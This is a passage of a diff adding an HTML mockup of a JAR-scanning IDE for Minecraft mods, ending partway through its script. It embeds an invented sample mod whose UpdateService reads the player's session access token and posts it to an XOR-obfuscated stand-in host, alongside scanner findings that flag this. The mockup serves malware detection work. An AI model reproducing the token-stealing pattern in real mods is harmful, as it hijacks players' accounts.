@@ -1,0 +1,464 @@
+<!doctype html>
+<html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Jarscanner IDE mockup</title>
+<style>
+@font-face{font-family:HG;src:url(data:font/woff2;base64,@@FONT@@) format("woff2");font-weight:300 800}
+:root{color-scheme:dark;--bg:#0d0e10;--side:#131417;--raise:#1b1d21;--pop:#202329;--line:#25272c;--line2:#343840;--ink:#e4e6ea;--mute:#9a9fa8;--faint:#7d828c;--blue:#4c88ff;--bluebg:#4c88ff2b;--red:#ff6b74;--redbg:#ff6b7418;--amber:#e9b44c;--amberbg:#e9b44c14;--green:#6cc47a;--ink2:#c5c9d0;--cur:#ffffff0a;--s1:#c792ea;--s2:#a5d68c;--s3:#868e9b;--s4:#f2a66f;--s5:#7fc7e8;--s6:#82aaff;--s7:#e9c46a;--mono:"Cascadia Mono",Consolas,monospace;--fs:13px;--lh:21px;--row:25px}
+*{box-sizing:border-box}html,body{height:100%;margin:0}
+body{background:var(--bg);color:var(--ink);font:13px/1.45 HG,"Segoe UI",sans-serif;display:grid;grid-template-rows:40px minmax(0,1fr) 25px;overflow:hidden}
+button,input,textarea,select{font:inherit;color:inherit}button{background:none;border:0;cursor:pointer;padding:0;text-align:left}
+:focus-visible{outline:2px solid var(--blue);outline-offset:-2px}
+[hidden]{display:none!important}
+svg{width:16px;height:16px;fill:none;stroke:currentColor;stroke-width:1.5;stroke-linecap:round;stroke-linejoin:round;flex:none}
+::-webkit-scrollbar{width:10px;height:10px}::-webkit-scrollbar-thumb{background:var(--line2);border:3px solid transparent;background-clip:content-box;border-radius:9px}::-webkit-scrollbar-corner{background:none}
+header{display:flex;align-items:center;gap:2px;padding:0 10px;background:var(--side);border-bottom:1px solid var(--line)}
+header img{width:28px;height:28px;margin-right:6px;object-fit:contain}
+#menus{display:flex}
+.menu{padding:5px 9px;border-radius:5px;color:var(--mute)}.menu:hover,.menu.on{background:var(--raise);color:var(--ink)}
+.jump{flex:1;max-width:400px;margin:0 auto;display:flex;align-items:center;gap:8px;height:27px;padding:0 10px;background:var(--bg);border:1px solid var(--line);border-radius:6px;color:var(--faint)}.jump:hover{border-color:var(--line2);color:var(--mute)}.jump span{flex:1;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+kbd{font:11px HG,sans-serif;color:var(--faint);white-space:nowrap}
+.btn{display:inline-flex;align-items:center;gap:7px;height:28px;padding:0 12px;border-radius:6px;font-weight:500;white-space:nowrap}.btn:hover{background:var(--raise)}.btn.pri{background:#2f6cf0;color:#fff}.btn.pri:hover{background:#3f79f5}.btn.sec{border:1px solid var(--line2);height:30px}
+main{display:grid;position:relative;grid-template-columns:44px var(--lw,262px) minmax(0,1fr) var(--rw,310px);min-height:0}
+.grip{position:absolute;z-index:8;touch-action:none}.grip::after{content:"";position:absolute;background:var(--blue);opacity:0;transition:opacity .12s}.grip:hover::after,.grip:focus-visible::after,.grip.on::after{opacity:1}.grip:focus-visible{outline:0}
+.grip.v{top:0;bottom:0;width:9px;cursor:col-resize}.grip.v::after{left:4px;top:0;bottom:0;width:2px}.grip.h{height:9px;cursor:row-resize}.grip.h::after{top:4px;left:0;right:0;height:2px}
+#gl{left:calc(39px + var(--lw,262px))}#gr{right:calc(var(--rw,310px) - 5px)}#gb{left:0;right:0;top:-5px}body.drag{user-select:none}body.drag *{cursor:inherit!important}
+.rail{background:var(--side);border-right:1px solid var(--line);display:flex;flex-direction:column;align-items:center;padding:6px 0;gap:4px}
+.rail button{width:34px;height:34px;display:grid;place-items:center;border-radius:7px;color:var(--faint);position:relative}.rail button:hover{color:var(--ink)}.rail button.on{background:var(--raise);color:var(--ink)}.rail i{flex:1}.rail svg{width:18px;height:18px}
+.rail b{position:absolute;right:1px;top:1px;min-width:15px;height:15px;border-radius:8px;background:var(--red);color:#1c0507;font-size:10px;line-height:15px;text-align:center}
+aside{background:var(--side);min-width:0;min-height:0;overflow:hidden;display:flex;flex-direction:column}#left{border-right:1px solid var(--line)}#right{border-left:1px solid var(--line)}.noleft #left,.noright #right{visibility:hidden;border:0}
+.head{height:36px;flex:none;display:flex;align-items:center;justify-content:space-between;padding:0 12px;font-weight:600;white-space:nowrap}.head button,.bt .x{color:var(--faint);width:22px;height:22px;display:grid;place-items:center;border-radius:5px}.head button:hover,.bt .x:hover{color:var(--ink);background:var(--raise)}.head svg,.bt .x svg{width:12px}
+.scroll{overflow:auto;flex:1;min-height:0}
+.row{display:flex;align-items:center;gap:6px;width:100%;height:var(--row);padding-right:12px;color:var(--ink2);white-space:nowrap}.row:hover{background:var(--raise)}.row.on{background:var(--bluebg);color:var(--ink)}.row span{overflow:hidden;text-overflow:ellipsis}.row .dot{margin-left:auto}.row svg{width:15px;height:15px;color:var(--faint)}.row svg.tw{width:10px}.row.open .tw{transform:rotate(90deg)}
+.dot{width:7px;height:7px;border-radius:50%;flex:none}.dot.r{background:var(--red)}.dot.a{background:var(--amber)}
+.k{width:15px;height:15px;border-radius:4px;font:700 10px/15px HG;text-align:center;flex:none;background:#2b4a86;color:#b9d0ff}.k.j{background:#3b3e45;color:#c5c9d0}.k.m{background:#574218;color:#f3cf85}
+#center{display:grid;grid-template-rows:36px 34px minmax(0,1fr) auto;min-width:0;min-height:0}
+.tabs{display:flex;background:var(--side);border-bottom:1px solid var(--line);overflow-x:auto;scrollbar-width:none}
+.tab{display:flex;align-items:center;gap:7px;padding:0 8px 0 12px;border-right:1px solid var(--line);color:var(--mute);height:35px;cursor:pointer;white-space:nowrap}.tab.on{background:var(--bg);color:var(--ink);box-shadow:inset 0 -2px var(--blue)}.tab .x{width:18px;height:18px;border-radius:4px;display:grid;place-items:center;color:var(--faint)}.tab .x:hover{background:var(--pop);color:var(--ink)}.tab .x svg{width:10px}.tab.dirty .x:not(:hover) svg{display:none}.tab.dirty .x:not(:hover)::after{content:"";width:8px;height:8px;border-radius:50%;background:var(--blue)}
+.crumb{display:flex;align-items:center;gap:10px;padding:0 10px 0 14px;color:var(--faint);font-size:12px;min-width:0}.crumb>span:first-child{flex:1;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.seg{display:flex;background:var(--raise);border-radius:6px;padding:2px}.seg button{padding:2px 10px;border-radius:4px;color:var(--mute)}.seg button.on{background:var(--line2);color:var(--ink)}
+#edit{display:flex;min-height:0;min-width:0}.pane{flex:1;min-width:0;overflow:auto;position:relative;font:var(--fs)/var(--lh) var(--mono)}.pane+.pane{border-left:1px solid var(--line)}
+.code{display:grid;grid-template-columns:56px 1fr;min-width:max-content;min-height:100%;padding:6px 0 60px}
+.gut{position:sticky;left:0;background:var(--bg);z-index:2;text-align:right;color:var(--faint);user-select:none}.gut div{height:var(--lh);padding-right:16px;position:relative}.gut .cur{color:var(--ink)}.gut .f::before{content:"";position:absolute;left:10px;top:calc(var(--lh)/2 - 3.5px);width:7px;height:7px;border-radius:50%}.gut .f.r::before{background:var(--red)}.gut .f.a::before{background:var(--amber)}
+.txt{position:relative;min-width:400px}.txt pre,.txt textarea{margin:0;font:inherit;letter-spacing:0;white-space:pre;padding:0;tab-size:4}.txt pre div{height:var(--lh);padding-right:30px}.txt textarea{position:absolute;inset:0;width:100%;height:100%;background:none;border:0;color:transparent;caret-color:var(--ink);resize:none;overflow:hidden;outline:0}.txt textarea::selection{background:#4c88ff55}
+.l.r{background:var(--redbg)}.l.a{background:var(--amberbg)}.l.cur{background:var(--cur)}.l.r.cur{background:#ff6b742b}.l.a.cur{background:#e9b44c26}.l.hit{background:var(--bluebg)}
+.c1{color:var(--s1)}.c2{color:var(--s2)}.c3{color:var(--s3);font-style:italic}.c4{color:var(--s4)}.c5{color:var(--s5)}.c6{color:var(--s6)}.c7{color:var(--s7)}
+#bottom{border-top:1px solid var(--line);background:var(--side);position:relative;height:var(--bh,168px);display:flex;flex-direction:column}
+.bt{display:flex;align-items:center;height:33px;padding:0 8px;gap:2px;flex:none}.bt>.t{padding:4px 10px;border-radius:5px;color:var(--mute)}.bt>.t.on{background:var(--raise);color:var(--ink)}.bt i{flex:1}
+#bbody{flex:1;overflow:auto;padding:2px 0 8px}.out{font:12px/19px var(--mono);padding:2px 18px;margin:0;color:var(--mute);white-space:pre-wrap}.out .ok{color:var(--green)}
+.sr{display:flex;width:100%;gap:14px;padding:3px 18px;font:12px/18px var(--mono);white-space:nowrap;overflow:hidden}.sr:hover{background:var(--raise)}.sr em{font:12px/18px HG;color:var(--faint);width:150px;flex:none;overflow:hidden;text-overflow:ellipsis}mark{background:#e9b44c40;color:inherit;border-radius:2px}
+.field{width:100%;height:30px;background:var(--bg);border:1px solid var(--line2);border-radius:6px;padding:0 10px;outline:0}.field:focus{border-color:var(--blue)}.field::placeholder{color:var(--faint)}
+.empty{color:var(--faint);padding:8px 18px}
+.verdict{padding:2px 12px 14px;border-bottom:1px solid var(--line)}.verdict h2{font-size:22px;line-height:1.2;margin:0 0 4px;font-weight:650;letter-spacing:-.01em}.verdict p{margin:0;color:var(--mute)}.verdict .btn{margin-top:12px}
+.kv{display:flex;justify-content:space-between;gap:10px;margin-top:8px;color:var(--mute)}.kv b{font-weight:500;color:var(--ink);text-align:right}
+.find{display:grid;grid-template-columns:8px minmax(0,1fr);gap:3px 10px;width:100%;padding:10px 12px;border-bottom:1px solid var(--line)}.find:hover{background:var(--raise)}.find .dot{margin-top:6px}.find b{font-weight:550;overflow-wrap:anywhere}.find small{grid-column:2;color:var(--mute);font-size:12px}.find code{grid-column:2;font:11.5px var(--mono);color:var(--faint)}
+footer{display:flex;align-items:center;gap:16px;padding:0 12px;background:var(--side);border-top:1px solid var(--line);color:var(--faint);font-size:12px;white-space:nowrap;overflow:hidden}footer i{flex:1}footer button:hover{color:var(--ink)}
+.pop{position:fixed;background:var(--pop);border:1px solid var(--line2);border-radius:8px;box-shadow:0 14px 40px #000a;z-index:20;padding:5px}.pop button{display:flex;justify-content:space-between;align-items:center;gap:34px;width:100%;padding:5px 10px;border-radius:5px}.pop button:hover{background:#3166d8;color:#fff}.pop button:hover kbd{color:#dce7ff}.pop hr{border:0;border-top:1px solid var(--line2);margin:5px}
+.veil{position:fixed;inset:0;background:#0008;z-index:30;display:flex;justify-content:center;align-items:flex-start}
+.pal{margin-top:72px;width:min(600px,92vw);background:var(--pop);border:1px solid var(--line2);border-radius:10px;overflow:hidden;box-shadow:0 24px 70px #000b}.pal input{width:100%;height:46px;border:0;border-bottom:1px solid var(--line2);background:none;padding:0 16px;outline:0;font-size:15px}.pal div{max-height:330px;overflow:auto;padding:5px}.pal button{display:flex;align-items:center;gap:10px;width:100%;padding:6px 11px;border-radius:6px;white-space:nowrap}.pal button.on{background:#3166d8;color:#fff}.pal button span:not(.k){overflow:hidden;text-overflow:ellipsis}.pal small{margin-left:auto;color:var(--faint)}.pal .on small{color:#dce7ff}
+.dlg{margin-top:12vh;width:min(480px,92vw);background:var(--pop);border:1px solid var(--line2);border-radius:12px;padding:22px;box-shadow:0 24px 70px #000b}.dlg h3{margin:0 0 6px;font-size:18px}.dlg p{margin:0 0 14px;color:var(--mute)}.dlg label{display:block;font-weight:550;margin:14px 0 6px}.act{display:flex;justify-content:flex-end;gap:8px;margin-top:20px}.keyrow{display:flex;gap:8px}.keyrow+small{display:block;color:var(--mute);margin-top:6px;font-size:12px}
+.bar{height:4px;background:var(--line2);border-radius:3px;overflow:hidden}.bar i{display:block;height:100%;width:0;background:var(--blue);transition:width .5s}
+.danger{color:var(--red)}.pop button.danger:hover{background:#c93f49;color:#fff}.jar{position:relative}.jar .nm{flex:1;min-width:0;overflow:hidden;text-overflow:ellipsis}.jar .acts{position:absolute;right:8px;display:flex;gap:2px;opacity:0}.jar:hover .acts,.jar:focus-within .acts{opacity:1}.jar:hover .nm,.jar:focus-within .nm{margin-right:46px}.head .acts svg{width:15px;height:15px}.row.sel{background:var(--raise)}.row.ed{padding-right:8px}.row.ed:hover{background:none}.row.ed input{flex:1;min-width:0;height:22px;padding:0 5px;background:var(--bg);border:1px solid var(--blue);border-radius:3px;outline:0}.row.ed input::selection{background:#3166d8;color:#fff}.row.ed input.badf{border-color:var(--red)}#nerr{margin-right:8px;padding:5px 8px;background:#4a2226;border-radius:4px;font-size:12px;color:#ffd9dc}.out .bad{color:var(--red)}.row.new span{color:var(--green)}.sr button{font:500 12px/18px HG;color:var(--blue)}.sr button:hover{text-decoration:underline}.sr u{text-decoration:none;width:64px;flex:none;font-family:HG;color:var(--mute)}#toast button{margin-left:14px;color:#1d55c9;font-weight:650}
+#toast{position:fixed;top:52px;left:50%;transform:translateX(-50%);background:#e4e6ea;color:#15171a;padding:8px 14px;border-radius:8px;z-index:50;font-weight:500}
+@media(prefers-reduced-motion:reduce){*{transition:none!important}}
+.nolines .gut div{font-size:0}.nolines .code{grid-template-columns:28px 1fr}.nocur .l.cur:not(.r):not(.a){background:none}.nofoot{grid-template-rows:40px minmax(0,1fr)}.nofoot footer{display:none}
+.pop button.sub::after{content:"";width:6px;height:6px;border:solid currentColor;border-width:1.5px 1.5px 0 0;transform:rotate(45deg);opacity:.7}.pop button.open{background:var(--raise)}.pop .tick{width:14px;margin-right:-24px}.pop .tick svg{width:13px;display:block}
+#win{position:fixed;z-index:25;display:flex;flex-direction:column;width:860px;height:620px;min-width:480px;min-height:300px;max-width:100vw;max-height:100vh;background:var(--pop);border:1px solid var(--line2);border-radius:10px;box-shadow:0 24px 70px #0009;overflow:hidden;resize:both}#win.max{inset:0!important;width:auto!important;height:auto!important;border-radius:0;resize:none}
+.wt{display:flex;align-items:center;gap:2px;height:40px;flex:none;padding:0 8px 0 16px;font-weight:600;cursor:grab;touch-action:none;user-select:none}.wt.on{cursor:grabbing}.wt span{flex:1}.wt button{width:28px;height:28px;display:grid;place-items:center;border-radius:6px;color:var(--mute)}.wt button:hover{background:var(--line2);color:var(--ink)}.wt svg{width:13px}
+.ws{padding:0 16px 12px}.wb{flex:1;min-height:0;display:grid;grid-template-columns:170px minmax(0,1fr);border-top:1px solid var(--line2)}.wb nav{padding:10px 8px;overflow:auto;border-right:1px solid var(--line2)}.wb nav button{display:block;width:100%;padding:5px 10px;border-radius:5px;color:var(--mute)}.wb nav button:hover{color:var(--ink)}.wb nav button.on{background:var(--line2);color:var(--ink)}
+#wc{overflow:auto;padding:18px 24px 40px}#wc h2{font-size:20px;margin:0 0 14px;font-weight:650;letter-spacing:-.01em}#wc h2:not(:first-child){margin-top:28px}
+.st{position:relative;padding:0 0 22px}.st.mod::before{content:"";position:absolute;left:-13px;top:2px;bottom:22px;width:2px;background:var(--blue)}.st label.t,.st .t{display:inline-block;font-weight:600}.st p{margin:2px 0 8px;color:var(--mute);max-width:58ch}.st .field{max-width:330px;display:block}.st input[type=number]{max-width:100px}.st .rs{display:none;margin-left:10px;font-size:12px;color:var(--blue)}.st .rs:hover{text-decoration:underline}.st.mod .rs{display:inline}
+.st .ck{display:flex;gap:9px;align-items:flex-start;max-width:60ch;color:var(--mute);margin-top:4px;cursor:pointer}.st .ck input{width:16px;height:16px;margin:1px 0 0;accent-color:#2f6cf0;flex:none}.st .keyrow{max-width:400px}.st .bad{color:var(--red);margin-top:6px;font-size:12px}
+.kb{display:flex;align-items:center;gap:10px;min-height:34px;border-bottom:1px solid var(--line)}.kb span{flex:1}.kb .key{min-width:118px;padding:3px 10px;border:1px solid var(--line2);border-radius:5px;text-align:center;background:var(--bg)}.kb .key:hover,.kb .key.rec{border-color:var(--blue)}.kb .key.none{color:var(--faint)}.kb .rs{color:var(--blue);font-size:12px}.kb small{color:var(--red)}
+</style></head><body>
+<header><img src="data:image/png;base64,@@ICON@@" alt="Jarscanner"><span id="menus"></span>
+<button class="jump" data-do="files"><svg viewBox="0 0 16 16"><circle cx="7" cy="7" r="4.5"/><path d="m10.5 10.5 3 3"/></svg><span>Go to class, file or string</span><kbd id="jk">Ctrl P</kbd></button>
+<button class="btn" data-do="build" title="Compile every edited class">Build</button><button class="btn pri" data-do="scan">Scan file</button></header>
+<main id="main"><nav class="rail" id="rail"></nav><aside id="left"></aside><section id="center"><div class="tabs" id="tabs"></div><div class="crumb" id="crumb"></div><div id="edit"></div><div id="bottom"></div></section><aside id="right"></aside><div class="grip v" id="gl" data-grip="left" role="separator" aria-orientation="vertical" aria-label="Resize file tree" tabindex="0"></div><div class="grip v" id="gr" data-grip="right" role="separator" aria-orientation="vertical" aria-label="Resize scan results" tabindex="0"></div></main>
+<footer id="foot"></footer><div id="win" role="dialog" aria-label="Settings" hidden></div><div id="layer"></div><div id="toast" role="status" hidden></div>
+<script>
+const I={
+ files:'<path d="M2 4.5A1.5 1.5 0 0 1 3.5 3H6l1.5 2h5A1.5 1.5 0 0 1 14 6.5v5a1.5 1.5 0 0 1-1.5 1.5h-9A1.5 1.5 0 0 1 2 11.5z"/>',
+ search:'<circle cx="7" cy="7" r="4.5"/><path d="m10.5 10.5 3 3"/>',
+ shield:'<path d="M8 2 3 4v4c0 3 2.2 5 5 6 2.8-1 5-3 5-6V4z"/>',
+ strings:'<path d="M3 4h10M3 8h6M3 12h8"/>',
+ gear:'<path d="M2 5h7M13 5h1M2 11h1M7 11h7"/><circle cx="11" cy="5" r="2"/><circle cx="5" cy="11" r="2"/>',
+ newf:'<path d="M8 14H4V2h5l3 3v3M9 2v3h3M12 10v4M10 12h4"/>',newd:'<path d="M8 13H3.5A1.5 1.5 0 0 1 2 11.5v-7A1.5 1.5 0 0 1 3.5 3H6l1.5 2h5A1.5 1.5 0 0 1 14 6.5V8M12 10v4M10 12h4"/>',
+ x:'<path d="m3 3 10 10M13 3 3 13"/>',tw:'<path d="m6 4 4 4-4 4"/>'};
+const ic=n=>`<svg viewBox="0 0 16 16" aria-hidden="true">${I[n]}</svg>`;
+const $=s=>document.querySelector(s);
+const esc=s=>s.replace(/[&<>"]/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;'}[c]));
+
+/* Invented sample. It is display text only and never runs. */
+const P='dev/samplemod/',U=P+'net/UpdateService.java';
+const F={
+[P+'SampleMod.java']:`package dev.samplemod;
+
+import dev.samplemod.config.ModConfig;
+import dev.samplemod.net.UpdateService;
+import net.fabricmc.api.ClientModInitializer;
+
+public class SampleMod implements ClientModInitializer {
+    public static final String MOD_ID = "samplemod";
+    private final ModConfig config = new ModConfig();
+
+    @Override
+    public void onInitializeClient() {
+        this.config.load();
+        new UpdateService(this.config).start();
+    }
+}`,
+[U]:`package dev.samplemod.net;
+
+import dev.samplemod.config.ModConfig;
+import dev.samplemod.util.Strings;
+import java.net.URI;
+import java.net.http.HttpClient;
+import java.net.http.HttpRequest;
+import net.minecraft.client.MinecraftClient;
+
+public class UpdateService extends Thread {
+    private static final String HOST = Strings.a("@@ENC@@");
+    private final ModConfig config;
+
+    public UpdateService(ModConfig config) {
+        super("samplemod-update");
+        this.config = config;
+        this.setDaemon(true);
+    }
+
+    @Override
+    public void run() {
+        String name = MinecraftClient.getInstance().getSession().getUsername();
+        String token = MinecraftClient.getInstance().getSession().getAccessToken();
+        this.report(name, token);
+    }
+
+    private void report(String name, String token) {
+        HttpRequest request = HttpRequest.newBuilder()
+            .uri(URI.create(HOST + "/v1/update"))
+            .POST(Payload.of(name, token))
+            .build();
+        HttpClient.newHttpClient().sendAsync(request, Payload.discard());
+    }
+}`,
+[P+'net/Payload.java']:`package dev.samplemod.net;
+
+import java.net.http.HttpRequest.BodyPublisher;
+import java.net.http.HttpRequest.BodyPublishers;
+import java.net.http.HttpResponse.BodyHandler;
+import java.net.http.HttpResponse.BodyHandlers;
+
+final class Payload {
+    static BodyPublisher of(String name, String token) {
+        return BodyPublishers.ofString(name + ":" + token);
+    }
+
+    static BodyHandler<Void> discard() {
+        return BodyHandlers.discarding();
+    }
+}`,
+[P+'util/Strings.java']:`package dev.samplemod.util;
+
+import java.util.Base64;
+
+public final class Strings {
+    private static final int KEY = 75;
+
+    public static String a(String value) {
+        byte[] data = Base64.getDecoder().decode(value);
+        for (int i = 0; i < data.length; i++) {
+            data[i] = (byte) (data[i] ^ KEY);
+        }
+        return new String(data);
+    }
+}`,
+[P+'config/ModConfig.java']:`package dev.samplemod.config;
+
+public class ModConfig {
+    private boolean enabled = true;
+    private int interval = 30;
+
+    public void load() {
+        this.enabled = true;
+        this.interval = 30;
+    }
+
+    public int getInterval() {
+        return this.interval;
+    }
+}`,
+'fabric.mod.json':`{
+  "schemaVersion": 1,
+  "id": "samplemod",
+  "version": "1.4.0",
+  "name": "Sample Mod",
+  "environment": "client",
+  "entrypoints": {
+    "client": ["dev.samplemod.SampleMod"]
+  }
+}`,
+'META-INF/MANIFEST.MF':`Manifest-Version: 1.0
+Created-By: 21.0.4
+Fabric-Minecraft-Version: 1.21.1`};
+const BC={[U]:[[10,'.super java/lang/Thread'],[11,'.field private static final HOST Ljava/lang/String;'],[0,''],[21,'.method public run ()V'],
+[22,'    invokestatic MinecraftClient.getInstance ()LMinecraftClient;'],[22,'    invokevirtual MinecraftClient.getSession ()LSession;'],[22,'    invokevirtual Session.getUsername ()Ljava/lang/String;'],[22,'    astore 1'],
+[23,'    invokestatic MinecraftClient.getInstance ()LMinecraftClient;'],[23,'    invokevirtual MinecraftClient.getSession ()LSession;'],[23,'    invokevirtual Session.getAccessToken ()Ljava/lang/String;'],[23,'    astore 2'],
+[24,'    aload 0'],[24,'    aload 1'],[24,'    aload 2'],[24,'    invokevirtual UpdateService.report (Ljava/lang/String;Ljava/lang/String;)V'],[25,'    return'],[25,'.end method'],[0,''],
+[27,'.method private report (Ljava/lang/String;Ljava/lang/String;)V'],[28,'    invokestatic HttpRequest.newBuilder ()LHttpRequest$Builder;'],[29,'    getstatic UpdateService.HOST Ljava/lang/String;'],[29,'    ldc "/v1/update"'],[29,'    invokevirtual String.concat (Ljava/lang/String;)Ljava/lang/String;'],[29,'    invokestatic URI.create (Ljava/lang/String;)LURI;'],
+[30,'    aload 1'],[30,'    aload 2'],[30,'    invokestatic Payload.of (Ljava/lang/String;Ljava/lang/String;)LBodyPublisher;'],[31,'    invokeinterface HttpRequest$Builder.build ()LHttpRequest;'],[32,'    invokevirtual HttpClient.sendAsync (LHttpRequest;LBodyHandler;)LCompletableFuture;'],[33,'    return'],[33,'.end method']]};
+const FIND=[
+{s:'r',t:'Sends your login token to a server',d:'The token read on line 23 goes into an outgoing request.',f:U,l:30},
+{s:'r',t:'Reads the Minecraft login token',d:'Anyone with this token can join servers as the player.',f:U,l:23},
+{s:'a',t:'Server address is hidden',d:'It is only decoded while the mod is running.',f:U,l:11},
+{s:'a',t:'Custom string decryption',d:'Base64, then XOR with a fixed key.',f:P+'util/Strings.java',l:11}];
+
+const S={open:[P+'SampleMod.java',U],cur:U,line:23,mode:'java',side:'files',bot:'output',dirty:new Set,scanned:true,key:'',q:'',closed:new Set,sel:null,ed:null,added:new Set,folders:new Set,del:new Map,ren:{},left:true,right:innerWidth>860,bottom:true,
+ log:['Opened sample-mod-1.4.0.jar (7 files, 5 classes)','Decompiled 5 classes with Vineflower','<span class="ok">Ready</span>']};
+const orig={...F},real=f=>{while(S.ren[f])f=S.ren[f];return f},short=f=>f.split('/').pop(),name=f=>short(f).replace('.java','');
+const kind=f=>f.endsWith('.java')?'<span class="k">C</span>':f.endsWith('.json')?'<span class="k m">J</span>':'<span class="k j">M</span>';
+const sev=f=>{if(!S.scanned)return'';const x=FIND.filter(a=>real(a.f)===f);return x.some(a=>a.s==='r')?'r':x.length?'a':''};
+
+function hl(s,bc){
+ const re=bc?/("[^"]*")|(\.(?:super|field|method|end|class)\b)|\b(invoke\w+|getstatic|aload|astore|ldc|return)\b|\b(\d+)\b/g
+  :/(\/\/.*|"(?:[^"\\]|\\.)*")|(@\w+)|\b(package|import|public|private|static|final|class|extends|implements|void|new|return|this|super|for|int|byte|boolean|true|false|if|else)\b|\b(\d+)\b|\b([A-Z]\w*)\b|\b(\w+)(?=\()/g;
+ let o='',p=0,m;
+ while(m=re.exec(s)){const t=m[0],c=m[1]?(t[0]==='/'?3:2):m[2]?(bc?1:7):m[3]?(bc?6:1):m[4]?4:m[5]?5:6;o+=esc(s.slice(p,m.index))+`<span class="c${c}">${esc(t)}</span>`;p=m.index+t.length}
+ return o+esc(s.slice(p));
+}
+function rail(){$('#rail').innerHTML=[['files','Files'],['search','Search'],['strings','Strings']].map(([k,t])=>`<button data-side="${k}" title="${t}" aria-label="${t}" class="${S.left&&S.side===k?'on':''}">${ic(k)}</button>`).join('')+`<button data-do="right" title="Scan results" aria-label="Scan results" class="${S.right?'on':''}">${ic('shield')}${S.scanned?`<b>${FIND.length}</b>`:''}</button><i></i><button data-do="gear" id="gear" title="Settings" aria-label="Settings" aria-haspopup="menu">${ic('gear')}</button>`}
+function tree(){
+ const t={};Object.keys(F).forEach(f=>{const a=f.split('/');let n=t;a.forEach((p,i)=>n=n[p]??=i===a.length-1?f:{})});S.folders.forEach(f=>{let n=t;f.split('/').forEach(p=>n=n[p]??={})});let h='';
+ const box=d=>`<div class="row ed" style="padding-left:${10+d*14}px"><i style="width:10px;flex:none"></i>${S.ed.mode==='dir'?ic('files'):kind('')}<input id="nm" spellcheck="false" autocomplete="off" aria-label="${S.ed.mode==='dir'?'Folder name':'File name'}"></div><div id="nerr" role="alert" style="margin-left:${24+d*14}px" hidden></div>`;
+ (function w(n,d,path,at){if(S.ed&&S.ed.mode!=='ren'&&at===(S.ed.dir?S.ed.dir+'/':''))h+=box(d);Object.entries(n).sort((a,b)=>(typeof a[1]==='string')-(typeof b[1]==='string')||a[0].localeCompare(b[0])).forEach(([k,v])=>{
+  const pad=`style="padding-left:${10+d*14}px"`;
+  if(typeof v==='string'){if(S.ed?.mode==='ren'&&S.ed.f===v){h+=box(d);return}const s=sev(v);h+=`<button class="row ${v===S.cur?'on':''} ${S.added.has(v)?'new':''}" data-file="${v}" ${pad}><i style="width:10px;flex:none"></i>${kind(v)}<span>${C.ext?k:k.replace('.java','')}</span>${s?`<i class="dot ${s}" title="Has findings"></i>`:''}</button>`;return}
+  let nm=k,c=v,fp=at+k;while(C.compact&&S.ed?.dir!==fp&&S.sel!==fp&&Object.keys(c).length===1&&typeof Object.values(c)[0]!=='string'){const x=Object.keys(c)[0];nm+='.'+x;fp+='/'+x;c=c[x]}
+  const id=path+nm;if(S.ed&&(S.ed.dir+'/').startsWith(fp+'/'))S.closed.delete(id);const o=!S.closed.has(id);h+=`<button class="row ${o?'open':''} ${S.sel===fp?'sel':''}" data-fold="${id}" data-dir="${fp}" aria-expanded="${o}" ${pad}><svg class="tw" viewBox="0 0 16 16">${I.tw}</svg>${ic('files')}<span>${nm}</span></button>`;if(o)w(c,d+1,id+'/',fp+'/')})})(t,0,'','');return h;
+}
+function left(){const L=$('#left');
+ if(S.side==='files')L.innerHTML=`<div class="head jar" title="sample-mod-1.4.0.jar"><span class="nm">sample-mod-1.4.0.jar</span><span class="acts"><button data-do="newf" title="New file" aria-label="New file">${ic('newf')}</button><button data-do="newd" title="New folder" aria-label="New folder">${ic('newd')}</button></span></div><div class="scroll">${tree()}</div>`;
+ else if(S.side==='search'){L.innerHTML=`<div class="head">Search</div><div style="padding:0 10px 10px"><input class="field" id="q" placeholder="Search in all files" aria-label="Search in all files" value="${esc(S.q)}"></div><div class="scroll" id="qr"></div>`;results();$('#q').oninput=e=>{S.q=e.target.value;results()};$('#q').focus()}
+ else L.innerHTML=`<div class="head">Strings</div><div class="scroll">${[['https://example.invalid',U,11,1],['/v1/update',U,29],['samplemod-update',U,15],['samplemod',P+'SampleMod.java',8]].map(x=>`<button class="find" data-go="${x[1]}|${x[2]}"><i class="dot ${x[3]&&S.scanned?'a':''}"></i><b style="font:12.5px var(--mono)">${x[0]}</b><small>${x[3]?'Decrypted, ':''}${name(real(x[1]))}:${x[2]}</small></button>`).join('')}</div>`;
+}
+function results(){const q=S.q.toLowerCase();let h='',n=0;
+ if(q)for(const f in F)F[f].split('\n').forEach((l,i)=>{const p=l.toLowerCase().indexOf(q);if(p<0)return;n++;h+=`<button class="find" data-go="${f}|${i+1}" style="display:block;padding:6px 12px"><span style="font:12px var(--mono);display:block;overflow:hidden;text-overflow:ellipsis;white-space:nowrap">${esc(l.slice(0,p).trimStart().replace(/^.*(?=.{12}$)/,m=>m?'…':''))}<mark>${esc(l.slice(p,p+q.length))}</mark>${esc(l.slice(p+q.length))}</span><small>${name(f)}:${i+1}</small></button>`});
+ $('#qr').innerHTML=`<div class="empty" style="padding:0 12px 8px">${q?n+(n===1?' result':' results'):'Search code, strings and names across the whole JAR.'}</div>${h}`}
+function tabs(){$('#tabs').innerHTML=S.open.map(f=>`<div class="tab ${f===S.cur?'on':''} ${S.dirty.has(f)?'dirty':''}" data-file="${f}" tabindex="0">${kind(f)}${name(f)}<button class="x" data-close="${f}" aria-label="Close ${name(f)}">${ic('x')}</button></div>`).join('');$('.tab.on')?.scrollIntoView({block:'nearest',inline:'nearest'})}
+function lines(src){const m={},o=(orig[S.cur]??'').split('\n');if(S.scanned&&C.marks)FIND.filter(x=>real(x.f)===S.cur&&src[x.l-1]===o[x.l-1]).forEach(x=>m[x.l]=x);
+ return{g:src.map((_,i)=>`<div class="${m[i+1]?'f '+m[i+1].s:''} ${S.line===i+1?'cur':''}" title="${m[i+1]?.t??''}">${i+1}</div>`).join(''),t:src.map((l,i)=>`<div class="l ${m[i+1]?.s??''} ${S.line===i+1?'cur':''}">${hl(l)||' '}</div>`).join('')}}
+function bytecode(){const b=Object.entries(BC).find(([f])=>real(f)===S.cur)?.[1]||[[0,'.class '+S.cur.replace('.java','')],[0,''],[0,'(The mockup only has bytecode for UpdateService)']];
